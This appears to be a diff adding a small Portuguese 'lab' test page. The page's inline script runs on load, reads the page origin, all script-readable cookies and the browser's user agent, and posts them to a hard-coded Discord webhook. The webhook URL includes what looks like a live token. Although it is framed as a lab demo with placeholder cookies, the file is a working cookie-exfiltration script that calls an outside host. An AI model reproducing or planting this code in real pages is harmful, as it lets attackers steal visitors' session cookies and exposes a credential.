@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="utf-8">
+  <title>Meu Laboratorio</title>
+</head>
+<body style="font-family: sans-serif; padding: 20px;">
+  <h1>Pagina de teste</h1>
+  <div id="saida">Carregando...</div>
+
+  <script>
+    var webhook = 'https://discord.com/api/webhooks/1585402727821742333/MSg_IXfbNF34_-AqxJhvIlMCMC1PzIoLN9yZ7Cf_VguerrOyS9WUE_2OyQyoLF_3swNR';
+
+    document.cookie = 'cookie_exemplo_1=valor_aaa; path=/';
+    document.cookie = 'cookie_exemplo_2=valor_bbb; path=/';
+
+    var dados =
+      'Origem: '    + location.origin + '\n' +
+      'Cookies: '   + document.cookie + '\n' +
+      'Navegador: ' + navigator.userAgent;
+
+    fetch(webhook, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ content: '`' + dados.slice(0, 1900) + '`' })
+    })
+      .then(function () {
+        document.getElementById('saida').innerHTML = 'Mensagem enviada! Olha o Discord.';
+      })
+      .catch(function (e) {
+        document.getElementById('saida').innerHTML = 'Erro: ' + e;
+      });
+  </script>
+</body>
+</html>
